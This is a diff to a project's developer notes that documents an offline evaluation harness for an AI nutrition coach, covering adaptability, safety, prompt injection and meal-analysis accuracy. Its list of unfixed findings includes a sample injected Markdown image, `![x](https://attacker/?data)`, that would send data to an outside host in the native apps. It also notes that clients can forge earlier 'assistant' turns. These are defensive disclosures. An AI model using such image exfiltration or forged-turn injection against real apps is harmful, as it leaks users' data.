@@ -510,6 +510,8 @@ npm run verify            # lint + emoji + avatar + unit + build + e2e
 npm run test:unit         # Node test runner, ~10 s: the coach adaptation rule
                           # and the retention SQL, which runs the real
                           # migrations in an in-process Postgres (Phase 14)
+npm run test:eval         # the coach evaluation harness (eval/), no network,
+                          # no key: request fidelity, the rule, parsers, engine
 npm run test:e2e          # Playwright, both browsers (builds first, ~5 min)
 npm run check:validation  # 137 recorded inputs through the zod form schemas
 npm run test:e2e:ui       # same, in the Playwright UI
@@ -862,6 +864,63 @@ Decisions left to the owner: whether this privacy change counts as "material"
 (the policy promises an in-app notice for those), and whether the privacy page
 should also list gender, which `coach-g` has always sent to Anthropic but the
 page does not name.
+
+## Coach evaluation harness (branch `eval/coach-evaluations`, 2026-11-28; no paid run yet)
+
+`eval/` holds four offline evaluations of the coach for the Springer chapter:
+adaptability, safety, prompt injection and meal-analysis accuracy.
+`eval/README.md` is the reference (commands, cost, limits). **No result exists
+yet: it was built without an API key.** The paid runs are one command each.
+
+What changed in production code, and only this:
+
+- **The prompts moved to `supabase/functions/_shared/coach-prompt.ts`**, a pure
+  module (no Deno, network or clock), because `coach-g/index.ts` starts a
+  server on import and nothing else could build its prompts. `index.ts` keeps
+  the I/O and calls it. No prompt string and no behaviour changed.
+- **`tests/unit/coach-prompt.test.ts` is the proof, and it is in
+  `npm run test:unit`.** It runs the real handler under Node (Supabase, Stripe
+  and Anthropic faked through a module resolve hook, the source untouched)
+  through 60 scenarios and compares the HTTP answer, the bytes of the Anthropic
+  request, the database calls and the log lines with
+  `tests/unit/fixtures/coach-g-baseline.json`, recorded from `9f93782` out of
+  git objects. **To change a prompt on purpose:** commit the change, set
+  `BASELINE_COMMIT` in `tests/unit/record-coach-g-baseline.mjs` to that commit,
+  and run it with `--write`. Never edit the fixture by hand.
+- Merging this branch redeploys `coach-g` (see "Edge Functions deploy on every
+  push to main"). The deployed prompt bytes do not change.
+
+Things that are easy to get wrong:
+
+1. **The harness has no prompt text of its own.** `eval/lib/production.ts`
+   imports the module above; `eval/tests/fidelity.test.ts` requires its request
+   bodies to equal the handler's as strings. If you add a field to the request
+   in `index.ts`, that test fails until the replica follows.
+2. **A paid run needs `--yes` and a key** (`ANTHROPIC_API_KEY` or the
+   git-ignored `eval/.env`). `--dry-run` writes every request and calls
+   nothing. Never print the key; the harness does not log it.
+3. **`eval/results/` and `eval/data/` are git-ignored.** Results are study
+   data, like `retention-exports/`. The Nutrition5k sample (100 dishes, 41 MB)
+   is pinned by `eval/meal/sample.lock.json`, which is committed.
+4. **Rubrics are frozen before a run.** `eval/*/rubric.md` are sent to the
+   judge verbatim. Editing one after results exist changes what was measured.
+5. **A node `.ts` file under `node_modules` loads as CommonJS**, where the
+   `npm:` resolve hook does not apply. The baseline recorder writes its
+   scratch tree to the OS temp folder for that reason.
+
+Found while building it, not fixed (outside the task; `src/` was off-limits):
+
+- `CoachMarkdown.jsx` renders a Markdown image as an `<img>` with a remote
+  address. On the web the enforcing CSP (`img-src`) blocks the request. The
+  native shells load local files and get no CSP header, so there an injected
+  `![x](https://attacker/?data)` would be fetched. A one-line `img` override in
+  the components map closes it. `eval/tests/design-facts.test.ts` asserts the
+  current behaviour and must be updated with the fix.
+- `coach-g` trusts the roles in the chat history the client sends, so a client
+  can forge earlier "assistant" turns. Whether that matters is what the
+  injection evaluation measures.
+- Plans are capped at 1,024 output tokens. Whether five-day plans get cut off
+  is unknown until the first run; the adaptability report counts it.
 
 ## Dependencies: November 2026 advisories and zod 4 (merged 2026-11-11, PR #5)
 
